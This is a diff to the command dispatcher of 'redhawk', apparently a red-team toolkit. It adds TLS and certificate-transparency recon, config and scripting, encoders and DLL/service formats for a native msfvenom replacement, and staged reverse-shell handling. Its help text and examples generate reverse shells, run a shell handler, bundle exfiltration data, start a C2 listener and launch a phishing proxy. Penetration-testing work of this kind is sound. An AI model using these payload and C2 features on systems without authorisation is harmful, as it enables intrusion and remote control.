@@ -6,10 +6,10 @@
 //! alias. A bare target defaults to the native port scan; any nmap engine
 //! switch switches the default to the nmap-backed scan.
 
-use crate::{c2, exfil, nmap, payload, portscan, recon, services, store, webscan};
+use crate::{c2, exfil, nmap, payload, portscan, recon, services, store, tls, webscan};
 use anyhow::{anyhow, bail, Context, Result};
 use serde::Serialize;
-use std::io::IsTerminal;
+use std::io::{IsTerminal, Write as _};
 use std::time::Duration;
 
 /// Options accepted alongside any command.
@@ -44,6 +44,8 @@ pub struct Opts {
     pub shellpath: Option<String>,
     pub dll: Option<String>,
     pub list_payloads: bool,
+    pub ct: bool,
+    pub encoder: Option<String>,
     /// Positional arguments: targets, or the trailing fields of `payload`.
     pub args: Vec<String>,
 }
@@ -95,6 +97,8 @@ pub fn canonical(name: &str) -> &str {
         "nikto" => "web",
         "shell" => "payload",
         "svc" => "services",
+        "cert" => "tls",
+        "crt" => "ct",
         "exit" | "q" => "quit",
         "?" => "help",
         other => other,
@@ -127,6 +131,8 @@ fn fixed_command(name: &str) -> Option<&'static str> {
         "scan" => "scan",
         "recon" => "recon",
         "web" => "web",
+        "tls" => "tls",
+        "ct" => "ct",
         "payload" => "payload",
         "msfvenom" => "msfvenom",
         "listener" => "listener",
@@ -135,11 +141,15 @@ fn fixed_command(name: &str) -> Option<&'static str> {
         "services" => "services",
         "profiles" => "profiles",
         "c2" => "c2",
+        "completions" => "completions",
+        "config" => "config",
+        "run" => "run",
         "help" => "help",
         "banner" => "banner",
         "version" => "version",
         "clear" => "clear",
         "quit" => "quit",
+        "phish" => "phish",
         _ => return None,
     })
 }
@@ -178,18 +188,19 @@ fn engine(tokens: &[String]) -> bool {
 }
 
 const COMMANDS: &[&str] = &[
-    "ports", "scan", "recon", "web", "payload", "msfvenom", "listener", "handler", "exfil",
-    "services", "profiles", "c2", "phish", "help", "banner", "version", "clear", "quit",
+    "ports", "scan", "recon", "web", "tls", "ct", "payload", "msfvenom", "listener", "handler",
+    "exfil", "services", "profiles", "c2", "run", "config", "completions", "phish", "help",
+    "banner", "version", "clear", "quit",
 ];
 const LONG_OPTIONS: &[&str] = &[
     "ports", "top", "top-ports", "timing", "threads", "timeout", "output", "dirs", "lhost",
     "host", "lport", "port", "payload", "format", "token", "obfuscate", "profile", "script",
     "args", "exitfunc", "cmd", "tag", "shell", "argv0", "rhost", "ahost", "cport", "scopeid",
     "shellpath", "dll", "json", "decrypt", "list", "no-ping", "syn", "connect", "service",
-    "udp", "scripts", "aggressive", "os", "discovery", "fragment", "no-dns",
+    "udp", "scripts", "aggressive", "os", "discovery", "fragment", "no-dns", "ct", "encoder",
 ];
 const SHORT_OPTIONS: &[&str] = &[
-    "p", "P", "l", "T", "t", "w", "o", "r", "F", "k", "L", "j", "d",
+    "p", "P", "l", "T", "t", "w", "o", "r", "F", "k", "L", "j", "d", "e",
 ];
 
 fn edit_distance(a: &str, b: &str) -> usize {
@@ -235,8 +246,13 @@ fn usage_hint(command: &str) -> &'static str {
     match command {
         "ports" => "usage: redhawk ports [options] <target...>   (-p <spec> | --top N)",
         "scan" => "usage: redhawk scan [options] <target...>   (-sV -sC -p 1-1024 -T4)",
-        "recon" => "usage: redhawk recon <domain|ip>",
+        "recon" => "usage: redhawk recon [--ct] <domain|ip>",
         "web" => "usage: redhawk web [options] <url>   (-r wordlist)",
+        "tls" => "usage: redhawk tls <host[:port]>",
+        "ct" => "usage: redhawk ct <domain>",
+        "completions" => "usage: redhawk completions <bash|zsh|fish|powershell>",
+        "config" => "usage: redhawk config [<key> <value>]",
+        "run" => "usage: redhawk run <file.rh>",
         "payload" => "usage: redhawk payload <kind> -l <lhost> -P <lport> [-o file] [--obfuscate base64|reverse]",
         "msfvenom" => "usage: redhawk msfvenom [-l <lhost>] [-P <lport>] [-p payload] [-F format] [-o <file>] [payload options]   (use -L to list payloads)",
         "listener" => "usage: redhawk listener -l <lhost> -P <lport> [-p payload] [-o file.rc]",
@@ -250,7 +266,7 @@ fn usage_hint(command: &str) -> &'static str {
 pub fn parse(command: &str, tokens: &[String]) -> Result<Opts> {
     // `-p` is nmap's port spec everywhere except the Metasploit helpers,
     // where it keeps msfvenom's meaning: payload name.
-    let payload_p = matches!(command, "payload" | "msfvenom" | "listener");
+    let payload_p = matches!(command, "payload" | "msfvenom" | "listener" | "handler");
     let mut o = Opts::default();
     let mut literal = false;
     let mut i = 0;
@@ -305,6 +321,7 @@ pub fn parse(command: &str, tokens: &[String]) -> Result<Opts> {
                     | "scopeid"
                     | "shellpath"
                     | "dll"
+                    | "encoder"
             );
             if inline.is_some() && !takes_value {
                 bail!("--{name} takes no value (got `{token}`)");
@@ -325,6 +342,7 @@ pub fn parse(command: &str, tokens: &[String]) -> Result<Opts> {
                 "json" => o.json = true,
                 "decrypt" => o.decrypt = true,
                 "list" => o.list_payloads = true,
+                "ct" => o.ct = true,
                 "ports" => o.ports = Some(value("ports")?),
                 "top" | "top-ports" => o.top = Some(number(&value("top")?, "--top")?),
                 "timing" => {
@@ -356,6 +374,7 @@ pub fn parse(command: &str, tokens: &[String]) -> Result<Opts> {
                 "scopeid" => o.scopeid = Some(number(&value("scopeid")?, "--scopeid")?),
                 "shellpath" => o.shellpath = Some(value("shellpath")?),
                 "dll" => o.dll = Some(value("dll")?),
+                "encoder" => o.encoder = Some(value("encoder")?),
                 "script" => {
                     o.nmap_args.push("--script".to_string());
                     o.nmap_args.push(value("script")?);
@@ -439,6 +458,7 @@ pub fn parse(command: &str, tokens: &[String]) -> Result<Opts> {
             'o' => o.output = Some(value('o')?),
             'r' => o.dirs = Some(value('r')?),
             'F' => o.format = Some(value('F')?),
+            'e' => o.encoder = Some(value('e')?),
             'k' => o.token = Some(value('k')?),
             'L' => {
                 if !glued.is_empty() {
@@ -467,6 +487,7 @@ pub fn dispatch(tokens: &[String]) -> Result<String> {
     let (command, rest) = route(tokens);
     let mut opts = parse(command, rest)?;
     check_options(command, &opts)?;
+    apply_config(command, &mut opts)?;
     if command == "ports" {
         if let Some(first) = opts.args.first() {
             if !first.contains(['.', ':', '/', '\\']) && !first.eq_ignore_ascii_case("localhost") {
@@ -494,6 +515,9 @@ pub fn dispatch(tokens: &[String]) -> Result<String> {
         "version" => Ok(format!("redhawk {}", env!("CARGO_PKG_VERSION"))),
         "quit" | "clear" => Ok(String::new()),
         "profiles" => {
+            if opts.json {
+                return as_json(&nmap::profiles());
+            }
             let mut out = String::new();
             for p in nmap::profiles() {
                 out.push_str(&format!("{:<12} {:<36} {}\n", p.id, p.args, p.description));
@@ -509,18 +533,29 @@ pub fn dispatch(tokens: &[String]) -> Result<String> {
             if query.trim().is_empty() {
                 bail!("usage: redhawk services <port|name>");
             }
-            Ok(services::format(&services::lookup(&query)).trim_end().to_string())
+            let found = services::lookup(&query);
+            if opts.json {
+                as_json(&found)
+            } else {
+                Ok(services::format(&found).trim_end().to_string())
+            }
         }
         "ports" => ports(&opts),
         "scan" => scan(&opts),
         "recon" => recon(&opts),
         "web" => web(&opts),
+        "tls" => tls_cmd(&opts),
+        "ct" => ct_cmd(&opts),
         "payload" => payload_cmd(&mut opts),
         "msfvenom" => msfvenom(&mut opts),
         "listener" => listener(&mut opts),
         "handler" => handler(&mut opts),
         "exfil" => exfil_cmd(&opts),
         "c2" => c2_cmd(&opts),
+        "completions" => completions(&opts),
+        "config" => config_cmd(&opts),
+        "run" => run_script(&opts),
+        "phish" => bail!("phish is handled by the top-level CLI/console, not as a script command"),
         other => {
             let hint = suggest(&other.to_ascii_lowercase(), COMMANDS)
                 .map(|s| format!("; did you mean `{s}`?"))
@@ -538,7 +573,11 @@ fn check_options(command: &str, o: &Opts) -> Result<()> {
     }
     let host_cmd = matches!(command, "payload" | "msfvenom" | "listener" | "handler" | "c2");
     let scan_cmd = matches!(command, "ports" | "scan");
-    let json_cmd = matches!(command, "ports" | "scan" | "recon" | "web");
+    let json_cmd = matches!(
+        command,
+        "ports" | "scan" | "recon" | "web" | "tls" | "ct" | "services" | "profiles"
+            | "payload" | "msfvenom" | "listener" | "exfil" | "config"
+    );
     let mut bad: Vec<&str> = Vec::new();
     if o.ports.is_some() && !scan_cmd {
         bad.push("-p");
@@ -564,11 +603,17 @@ fn check_options(command: &str, o: &Opts) -> Result<()> {
     if o.lport.is_some() && !host_cmd {
         bad.push("-P");
     }
-    if o.payload.is_some() && !matches!(command, "payload" | "msfvenom" | "listener") {
+    if o.payload.is_some() && !matches!(command, "payload" | "msfvenom" | "listener" | "handler") {
         bad.push("-p/--payload");
     }
     if o.format.is_some() && command != "msfvenom" {
         bad.push("-F");
+    }
+    if o.encoder.is_some() && command != "msfvenom" {
+        bad.push("-e/--encoder");
+    }
+    if o.ct && command != "recon" {
+        bad.push("--ct");
     }
     if o.token.is_some() && command != "c2" {
         bad.push("-k");
@@ -604,7 +649,8 @@ fn check_options(command: &str, o: &Opts) -> Result<()> {
     }
     let output_cmd = matches!(
         command,
-        "ports" | "scan" | "recon" | "web" | "payload" | "msfvenom" | "listener" | "exfil"
+        "ports" | "scan" | "recon" | "web" | "tls" | "ct" | "payload" | "msfvenom"
+            | "listener" | "exfil"
     );
     if o.output.is_some() && !output_cmd {
         bad.push("-o");
@@ -638,6 +684,190 @@ fn as_json<T: Serialize>(value: &T) -> Result<String> {
     Ok(serde_json::to_string_pretty(value)?)
 }
 
+const CONFIG_KEYS: &[&str] = &["threads", "timeout", "timing", "top"];
+
+fn validate_config_value(key: &str, value: &str) -> Result<()> {
+    match key {
+        "threads" => {
+            let n: usize = value.parse().map_err(|_| anyhow!("threads must be 1-4096"))?;
+            if !(1..=4096).contains(&n) {
+                bail!("threads must be 1-4096");
+            }
+        }
+        "timeout" => {
+            let n: u64 = value.parse().map_err(|_| anyhow!("timeout must be milliseconds >= 50"))?;
+            if n < 50 {
+                bail!("timeout must be >= 50 ms");
+            }
+        }
+        "timing" => {
+            let n: u8 = value.parse().map_err(|_| anyhow!("timing must be 0-5"))?;
+            if n > 5 {
+                bail!("timing must be 0-5");
+            }
+        }
+        "top" => {
+            let n: usize = value.parse().map_err(|_| anyhow!("top must be 1-65535"))?;
+            if n == 0 || n > 65535 {
+                bail!("top must be 1-65535");
+            }
+        }
+        other => bail!("unknown config key {other:?}; valid keys: {}", CONFIG_KEYS.join(", ")),
+    }
+    Ok(())
+}
+
+/// Fill unset options from `config`. Only options the command accepts are
+/// applied, and explicit flags always win.
+fn apply_config(command: &str, opts: &mut Opts) -> Result<()> {
+    if !matches!(command, "ports" | "scan" | "web") {
+        return Ok(());
+    }
+    for (key, value) in store::load_config()? {
+        if let Err(e) = validate_config_value(&key, &value) {
+            eprintln!("[!] ignoring config {key}: {e}");
+            continue;
+        }
+        match key.as_str() {
+            "threads" if matches!(command, "ports" | "web") && opts.threads.is_none() => {
+                opts.threads = Some(value.parse()?);
+            }
+            "timeout" if command == "ports" && opts.timeout_ms.is_none() => {
+                opts.timeout_ms = Some(value.parse()?);
+            }
+            "timing" if matches!(command, "ports" | "scan") && opts.timing.is_none() => {
+                opts.timing = Some(value.parse()?);
+            }
+            "top" if matches!(command, "ports" | "scan") && opts.top.is_none() => {
+                opts.top = Some(value.parse()?);
+            }
+            _ => {}
+        }
+    }
+    Ok(())
+}
+
+fn config_cmd(opts: &Opts) -> Result<String> {
+    let path = store::config_path()?;
+    match opts.args.as_slice() {
+        [] => {
+            let entries = store::load_config()?;
+            if opts.json {
+                let map: std::collections::BTreeMap<String, String> = entries.into_iter().collect();
+                return as_json(&map);
+            }
+            if entries.is_empty() {
+                return Ok(format!("no config set ({})", path.display()));
+            }
+            let mut out = String::new();
+            for (k, v) in entries {
+                out.push_str(&format!("{k}={v}\n"));
+            }
+            out.push_str(&format!("# {}", path.display()));
+            Ok(out)
+        }
+        [key] => {
+            let entries = store::load_config()?;
+            let value = entries
+                .into_iter()
+                .find(|(k, _)| k == key)
+                .map(|(_, v)| v)
+                .ok_or_else(|| anyhow!("config key {key:?} is not set"))?;
+            if opts.json {
+                return as_json(&serde_json::json!({ "key": key, "value": value }));
+            }
+            Ok(format!("{key}={value}"))
+        }
+        [key, value] => {
+            validate_config_value(key, value)?;
+            store::set_config(key, value)?;
+            if opts.json {
+                return as_json(&serde_json::json!({ "key": key, "value": value, "path": path }));
+            }
+            Ok(format!("{key}={value} (written to {})", path.display()))
+        }
+        _ => bail!("usage: redhawk config [<key> <value>]"),
+    }
+}
+
+fn completions(opts: &Opts) -> Result<String> {
+    let shell = opts
+        .args
+        .first()
+        .ok_or_else(|| anyhow!("usage: redhawk completions <bash|zsh|fish|powershell>"))?
+        .to_ascii_lowercase();
+    if opts.args.len() > 1 {
+        bail!("completions takes one shell name");
+    }
+    let cmds = COMMANDS.join(" ");
+    let opts_dash: Vec<String> = SHORT_OPTIONS
+        .iter()
+        .map(|o| format!("-{o}"))
+        .chain(LONG_OPTIONS.iter().map(|o| format!("--{o}")))
+        .collect();
+    let opts_list = opts_dash.join(" ");
+    let script = match shell.as_str() {
+        "bash" => format!(
+            "_redhawk() {{\n    local cur=\"${{COMP_WORDS[COMP_CWORD]}}\"\n    if [[ \"$cur\" == -* ]]; then\n        COMPREPLY=( $(compgen -W \"{opts_list}\" -- \"$cur\") )\n    else\n        COMPREPLY=( $(compgen -W \"{cmds}\" -- \"$cur\") )\n    fi\n}}\ncomplete -F _redhawk redhawk"
+        ),
+        "zsh" => format!(
+            "#compdef redhawk\n_redhawk() {{\n    local -a cmds opts\n    cmds=({cmds})\n    opts=({opts_list})\n    _describe -t commands 'command' cmds\n    _describe -t options 'option' opts\n}}\ncompdef _redhawk redhawk"
+        ),
+        "fish" => format!(
+            "complete -c redhawk -f -n '__fish_use_subcommand' -a '{cmds}'\ncomplete -c redhawk -f -a '{opts_list}'"
+        ),
+        "powershell" | "pwsh" => {
+            let mut words: Vec<String> = COMMANDS.iter().map(|w| format!("'{w}'")).collect();
+            words.extend(SHORT_OPTIONS.iter().map(|w| format!("'-{w}'")));
+            words.extend(LONG_OPTIONS.iter().map(|w| format!("'--{w}'")));
+            format!(
+                "Register-ArgumentCompleter -Native -CommandName redhawk -ScriptBlock {{\n    param($wordToComplete, $commandAst, $cursorPosition)\n    $words = @({})\n    $words | Where-Object {{ $_ -like \"$wordToComplete*\" }} | ForEach-Object {{\n        [System.Management.Automation.CompletionResult]::new($_, $_, 'ParameterValue', $_)\n    }}\n}}",
+                words.join(",")
+            )
+        }
+        other => bail!("unsupported shell {other:?}; supported: bash, zsh, fish, powershell"),
+    };
+    Ok(script)
+}
+
+fn run_script(opts: &Opts) -> Result<String> {
+    let path = opts
+        .args
+        .first()
+        .ok_or_else(|| anyhow!("usage: redhawk run <file.rh>"))?;
+    if opts.args.len() > 1 {
+        bail!("run takes one script file");
+    }
+    let text = std::fs::read_to_string(path).with_context(|| format!("read {path}"))?;
+    let mut out = String::new();
+    for (i, raw) in text.lines().enumerate() {
+        let line = strip_comment(raw).trim();
+        if line.is_empty() {
+            continue;
+        }
+        let tokens = split(line).with_context(|| format!("{path}:{}", i + 1))?;
+        if tokens.is_empty() {
+            continue;
+        }
+        let cmd = canonical(tokens[0].as_str());
+        if matches!(cmd, "run" | "quit" | "clear" | "phish" | "handler") {
+            bail!("{path}:{}: `{cmd}` is not allowed inside a script", i + 1);
+        }
+        let chunk = dispatch(&tokens).map_err(|e| anyhow!("{path}:{}: {e:#}", i + 1))?;
+        if !chunk.is_empty() {
+            if !out.is_empty() && !out.ends_with('\n') {
+                out.push('\n');
+            }
+            out.push_str(&chunk);
+            if !out.ends_with('\n') {
+                out.push('\n');
+            }
+        }
+    }
+    store::append_history("run", path, &format!("{} lines", text.lines().count()));
+    Ok(out.trim_end().to_string())
+}
+
 fn ports(opts: &Opts) -> Result<String> {
     if opts.args.is_empty() {
         bail!("usage: redhawk ports [options] <target...>   (-p <spec> | --top N)");
@@ -662,13 +892,27 @@ fn ports(opts: &Opts) -> Result<String> {
     // Targets run side by side, sharing the thread budget so N targets do not
     // multiply the concurrency or the runtime.
     let per_target = (threads / opts.args.len()).max(1);
+    let single_progress = opts.args.len() == 1 && std::io::stderr().is_terminal() && !opts.json;
+    let progress_state = std::sync::Mutex::new(std::time::Instant::now());
+    let progress_cb = |done: usize, total: usize| {
+        let mut last = progress_state.lock().unwrap_or_else(|e| e.into_inner());
+        if done == total || last.elapsed() >= Duration::from_millis(200) {
+            eprint!("\r\x1b[2K[ports] {done}/{total} checked");
+            let _ = std::io::stderr().flush();
+            *last = std::time::Instant::now();
+        }
+    };
+    let progress: Option<&(dyn Fn(usize, usize) + Sync)> =
+        if single_progress { Some(&progress_cb) } else { None };
     let results: Vec<Result<portscan::ScanReport>> = std::thread::scope(|s| {
         let handles: Vec<_> = opts
             .args
             .iter()
             .map(|target| {
                 let selected = &selected;
-                s.spawn(move || portscan::scan(target, selected, per_target, timeout))
+                s.spawn(move || {
+                    portscan::scan(target, selected, per_target, timeout, progress)
+                })
             })
             .collect();
         handles
@@ -676,6 +920,9 @@ fn ports(opts: &Opts) -> Result<String> {
             .map(|h| h.join().unwrap_or_else(|_| Err(anyhow!("scanner thread panicked"))))
             .collect()
     });
+    if single_progress {
+        eprintln!();
+    }
     let mut reports = Vec::new();
     let mut failures: Vec<String> = Vec::new();
     for (target, result) in opts.args.iter().zip(results) {
@@ -810,11 +1057,21 @@ fn recon(opts: &Opts) -> Result<String> {
     if opts.args.len() > 1 {
         bail!("recon takes one target");
     }
-    let result = recon::run_all(target);
+    let mut result = recon::run_all(target);
+    if opts.ct {
+        let ct = recon::ct_lookup(target);
+        result.ct_subdomains = ct.subdomains;
+        result.ct_error = ct.error;
+    }
     store::append_history(
         "recon",
         target,
-        &format!("{} addresses, {} subdomains", result.addresses.len(), result.subdomains.len()),
+        &format!(
+            "{} addresses, {} subdomains, {} CT subdomains",
+            result.addresses.len(),
+            result.subdomains.len(),
+            result.ct_subdomains.len()
+        ),
     );
     let text = if opts.json {
         as_json(&result)?
@@ -846,6 +1103,60 @@ fn web(opts: &Opts) -> Result<String> {
         as_json(&report)?
     } else {
         webscan::format(&report)
+    };
+    emit(opts, text)
+}
+
+fn tls_cmd(opts: &Opts) -> Result<String> {
+    let target = opts
+        .args
+        .first()
+        .ok_or_else(|| anyhow!("usage: redhawk tls <host[:port]>"))?;
+    if opts.args.len() > 1 {
+        bail!("tls takes one host[:port]");
+    }
+    let report = tls::audit(target)?;
+    store::append_history(
+        "tls",
+        target,
+        &format!(
+            "{} {}",
+            report.protocol.as_deref().unwrap_or("unknown"),
+            report.cipher.as_deref().unwrap_or("unknown")
+        ),
+    );
+    let text = if opts.json {
+        as_json(&report)?
+    } else {
+        tls::format(&report)
+    };
+    emit(opts, text)
+}
+
+fn ct_cmd(opts: &Opts) -> Result<String> {
+    let domain = opts
+        .args
+        .first()
+        .ok_or_else(|| anyhow!("usage: redhawk ct <domain>"))?;
+    if opts.args.len() > 1 {
+        bail!("ct takes one domain");
+    }
+    let result = recon::ct_lookup(domain);
+    store::append_history(
+        "ct",
+        domain,
+        &format!("{} subdomains", result.subdomains.len()),
+    );
+    if let Some(err) = &result.error {
+        if opts.json {
+            return emit(opts, as_json(&result)?);
+        }
+        bail!("{err}");
+    }
+    let text = if opts.json {
+        as_json(&result)?
+    } else {
+        recon::format_ct(&result)
     };
     emit(opts, text)
 }
@@ -884,6 +1195,15 @@ fn payload_cmd(opts: &mut Opts) -> Result<String> {
         text = payload::obfuscate(&text, method)?;
     }
     store::append_history("payload", &lhost, &kind);
+    if opts.json {
+        let doc = serde_json::json!({
+            "kind": kind,
+            "lhost": lhost,
+            "lport": lport,
+            "payload": text,
+        });
+        return emit(opts, as_json(&doc)?);
+    }
     emit(opts, text)
 }
 
@@ -931,10 +1251,15 @@ fn msf_list() -> String {
             unsupported.push(format!("  {:<44} {}", p.name, p.reason));
         }
     }
+    let staged: Vec<String> = redhawk_msf::staged_names()
+        .map(|n| format!("  {n}"))
+        .collect();
     format!(
-        "supported payloads ({})\n{}\nunsupported payloads ({})\n{}",
+        "supported payloads ({})\n{}\nstaged shell payloads ({})\n{}\nunsupported payloads ({})\n{}",
         supported.len(),
         supported.join("\n"),
+        staged.len(),
+        staged.join("\n"),
         unsupported.len(),
         unsupported.join("\n")
     )
@@ -948,6 +1273,31 @@ fn msfvenom(opts: &mut Opts) -> Result<String> {
             || opts.payload.is_some()
             || opts.format.is_some()
             || opts.output.is_some()
+            || opts.ports.is_some()
+            || opts.top.is_some()
+            || opts.timing.is_some()
+            || opts.threads.is_some()
+            || opts.timeout_ms.is_some()
+            || !opts.nmap_args.is_empty()
+            || opts.profile.is_some()
+            || opts.dirs.is_some()
+            || opts.token.is_some()
+            || opts.obfuscate.is_some()
+            || opts.exitfunc.is_some()
+            || opts.cmd.is_some()
+            || opts.tag.is_some()
+            || opts.shell.is_some()
+            || opts.argv0.is_some()
+            || opts.rhost.is_some()
+            || opts.ahost.is_some()
+            || opts.cport.is_some()
+            || opts.scopeid.is_some()
+            || opts.shellpath.is_some()
+            || opts.dll.is_some()
+            || opts.ct
+            || opts.encoder.is_some()
+            || opts.json
+            || opts.decrypt
         {
             bail!("-L/--list takes no other options or arguments");
         }
@@ -990,6 +1340,7 @@ fn msfvenom(opts: &mut Opts) -> Result<String> {
         dll: opts.dll.clone(),
         scopeid: opts.scopeid,
         shellpath: opts.shellpath.clone(),
+        encoder: opts.encoder.clone(),
     };
     match redhawk_msf::build_with(&name, &ro, Some(&fmt))? {
         redhawk_msf::Output::Binary(bytes) => {
@@ -1002,19 +1353,57 @@ fn msfvenom(opts: &mut Opts) -> Result<String> {
                 &ro.lhost,
                 &format!("{name} ({fmt}) -> {path} ({} bytes)", bytes.len()),
             );
+            if opts.json {
+                let doc = serde_json::json!({
+                    "payload": name,
+                    "format": fmt,
+                    "path": path,
+                    "bytes": bytes.len(),
+                });
+                return as_json(&doc);
+            }
             Ok(format!("wrote {path} ({name}, {fmt}, {} bytes)", bytes.len()))
         }
         redhawk_msf::Output::Text(text) => {
             store::append_history("msfvenom", &ro.lhost, &format!("{name} ({fmt})"));
+            if opts.json {
+                let doc = serde_json::json!({
+                    "payload": name,
+                    "format": fmt,
+                    "output": text,
+                });
+                return emit(opts, as_json(&doc)?);
+            }
             emit(opts, text)
         }
     }
 }
 
+/// Drop an unquoted `#` comment that starts a line or follows whitespace.
+fn strip_comment(line: &str) -> &str {
+    let mut quote: Option<char> = None;
+    let mut prev_space = true;
+    for (i, ch) in line.char_indices() {
+        match quote {
+            Some(q) if ch == q => quote = None,
+            Some(_) => {}
+            None if ch == '"' || ch == '\'' => quote = Some(ch),
+            None if ch == '#' && (i == 0 || prev_space) => return &line[..i],
+            None => {}
+        }
+        prev_space = ch.is_whitespace();
+    }
+    line
+}
+
 fn handler(opts: &mut Opts) -> Result<String> {
-    let usage = "usage: redhawk handler -l <lhost> -P <lport>";
+    let usage = "usage: redhawk handler [-p payload] -l <lhost> -P <lport>";
     let (lhost, lport) = shell_target(opts, usage)?;
-    redhawk_msf::run_handler(&lhost, lport)?;
+    let stage = match &opts.payload {
+        Some(name) => redhawk_msf::stage_for(name)?,
+        None => None,
+    };
+    redhawk_msf::run_handler_stage(&lhost, lport, stage)?;
     Ok(String::new())
 }
 
@@ -1023,6 +1412,15 @@ fn listener(opts: &mut Opts) -> Result<String> {
     let (lhost, lport) = shell_target(opts, usage)?;
     let name = opts.payload.as_deref().unwrap_or(payload::DEFAULT_MSF_HANDLER);
     let script = payload::msf_handler(name, &lhost, lport)?;
+    if opts.json {
+        let doc = serde_json::json!({
+            "payload": name,
+            "lhost": lhost,
+            "lport": lport,
+            "script": script,
+        });
+        return emit(opts, as_json(&doc)?);
+    }
     emit(opts, script)
 }
 
@@ -1038,6 +1436,15 @@ fn exfil_cmd(opts: &Opts) -> Result<String> {
     };
     let size = std::fs::metadata(&out).map(|m| m.len()).unwrap_or(0);
     store::append_history("exfil", path, &format!("{} ({} bytes)", out.display(), size));
+    if opts.json {
+        let doc = serde_json::json!({
+            "input": path,
+            "decrypt": opts.decrypt,
+            "output": out.display().to_string(),
+            "bytes": size,
+        });
+        return as_json(&doc);
+    }
     Ok(format!("{} ({} bytes)", out.display(), size))
 }
 
@@ -1144,16 +1551,21 @@ USAGE
 COMMANDS
   ports      native TCP connect scan, in-process (default for a bare target)
   scan       nmap-backed scan: version, scripts, OS, UDP
-  recon      whois + DNS + subdomain sweep
-  web        nikto-style checks, optional directory brute-force
+  recon      whois + DNS + subdomain sweep (--ct adds crt.sh)
+  web        nikto-style checks, tech fingerprint, optional directory brute-force
+  tls        TLS audit: protocols, cipher, certificate, chain, ALPN
+  ct         certificate transparency subdomains via crt.sh
   payload    reverse shells
-  msfvenom   native msfvenom replacement: generate shellcode/ELF/EXE
+  msfvenom   native msfvenom replacement: generate shellcode/ELF/EXE/DLL/service
   listener   print a Metasploit multi/handler resource script
   handler    native reverse-shell handler (binds and bridges to your terminal)
   exfil      gzip + AES-256-GCM bundle
   services   nmap-services lookup
   profiles   list nmap scan profiles
   c2         token-gated HTTP listener (CLI: c2 [host:port] -k token)
+  run        execute commands from a script file (one command per line, # comments)
+  config     view or set defaults (threads, timeout, timing, top)
+  completions  shell completion script: bash, zsh, fish, powershell
   phish      launch RedHawk Phish (evilginx2 fork): redhawk phish [flags]
   banner     print the RedHawk banner
   clear      clear the screen
@@ -1166,6 +1578,7 @@ TARGET OPTIONS
   -t <n>        threads                                 ports, scan, web
   -w <ms>       connect timeout                         ports
   -r <file>     wordlist for directory brute-force      web
+  --ct          include certificate transparency lookup recon
 
 SCAN SWITCHES (nmap engine, long forms in parentheses)
   -sT (--connect)  -sS (--syn)  -sV (--service)  -sU (--udp)
@@ -1179,23 +1592,30 @@ OUTPUT
 
 PAYLOADS AND C2
   payload <kind> -l <lhost> -P <lport> [-o file] [--obfuscate base64|reverse]
-  msfvenom [-l <lhost>] [-P <lport>] [-p payload] [-F format] [-o <file>] [payload options]
+  msfvenom [-l <lhost>] [-P <lport>] [-p payload] [-F format] [-e encoder] [-o <file>] [payload options]
   msfvenom -L, --list   list supported/unsupported Metasploit payloads
   listener -l <lhost> -P <lport> [-p payload] [-o file.rc]
-  handler -l <lhost> -P <lport>
+  handler [-p payload] -l <lhost> -P <lport>
   msfvenom payloads: 137 native Metasploit 6.5.9 payloads verified byte-for-byte
     (linux/bsd/osx/solaris/windows/aix shell reverse/bind/find/exec,
-    cmd/unix|windows script payloads, ...); 188 unsupported with reasons (meterpreter,
-    PowerShell, python/ruby/php/nodejs/java generators, ...)
+    cmd/unix|windows script payloads, ...); plus 2 Linux staged shell payloads
+    (linux/x64/shell/reverse_tcp, linux/x86/shell/reverse_tcp) whose stage the
+    native handler sends when given the same -p; 188 unsupported with reasons
+    (meterpreter, PowerShell, python/ruby/php/nodejs/java generators, ...)
   msfvenom options: --exitfunc process|thread|seh|none  --cmd <command>
     --tag <tag>  --shell <path>  --argv0 <name>  --rhost <ip>  --ahost <ip>
     --cport <port>  --scopeid <n>  --dll <path>  --shellpath <path>
+    -e/--encoder xor:<byte>|rc4:<passphrase>  (byte transform only, no decoder
+    stub; raw and text formats; not AV evasion; rejected for binary containers)
     options not read by the chosen payload are rejected
-  msfvenom formats: raw, elf, exe (windows/x64), c, csharp, python, bash, hex, base64
-    raw/elf/exe require -o; -l/-P omitted when payload does not need them
-    (bind payloads ignore -l); default format is exe for windows/x64, raw for
-    32-bit windows, elf for linux/x64 and linux/x86, raw otherwise
+  msfvenom formats: raw, elf, exe, exe-service, dll, c, csharp, python, bash, hex, base64
+    binary containers (raw/elf/exe/exe-service/dll) require -o; exe and
+    exe-service and dll accept windows/x64 and windows (x86) payloads;
+    -l/-P omitted when payload does not need them (bind payloads ignore -l);
+    default format is exe for windows/x64, raw for 32-bit windows, elf for
+    linux/x64 and linux/x86, raw otherwise
   handler lhost must be an IP (0.0.0.0 for all interfaces); Ctrl+C stops it
+  tls <host[:port]>: uses openssl when installed, otherwise curl fallback
   c2 [host:port] [-l host] [-P port] [-k token]
 
 CONSOLE C2
@@ -1219,9 +1639,13 @@ EXAMPLES
   redhawk ports -p- -T5 10.0.0.5
   redhawk scan -sV -sC --top 500 10.0.0.5
   redhawk web -r words.txt https://lab.local
+  redhawk tls example.com
+  redhawk recon --ct example.com
   redhawk payload bash -l 10.0.0.5 -P 4444
   redhawk msfvenom -l 10.0.0.5 -P 4444 -p linux/x64/shell_reverse_tcp -F elf -o shell.elf
   redhawk handler -l 0.0.0.0 -P 4444
+  redhawk run recon.rh
+  redhawk completions bash
   redhawk phish -developer
 
   Options follow the command word; a bare target runs `ports`.
@@ -1362,6 +1786,9 @@ mod tests {
         assert!(parse("msfvenom", &toks("--list")).unwrap().list_payloads);
         assert!(parse("msfvenom", &toks("-L1")).is_err());
         assert!(parse("msfvenom", &toks("--list=1")).is_err());
+        let h = parse("handler", &toks("-p linux/x64/shell/reverse_tcp -l 127.0.0.1 -P 4444")).unwrap();
+        assert_eq!(h.payload.as_deref(), Some("linux/x64/shell/reverse_tcp"));
+        assert!(check_options("handler", &h).is_ok());
     }
 
     #[test]
@@ -1369,7 +1796,9 @@ mod tests {
         let listing = dispatch(&toks("msfvenom -L")).unwrap();
         assert!(listing.contains("supported payloads (137)"));
         assert!(listing.contains("unsupported payloads (188)"));
+        assert!(listing.contains("staged shell payloads (2)"));
         assert!(listing.contains("  windows/x64/shell_reverse_tcp"));
+        assert!(listing.contains("  linux/x64/shell/reverse_tcp"));
         assert!(listing.contains("meterpreter"));
 
         let text = dispatch(&toks("msfvenom -p linux/x64/shell_reverse_tcp -l 10.0.0.5 -P 4444 -F c")).unwrap();
@@ -1384,6 +1813,47 @@ mod tests {
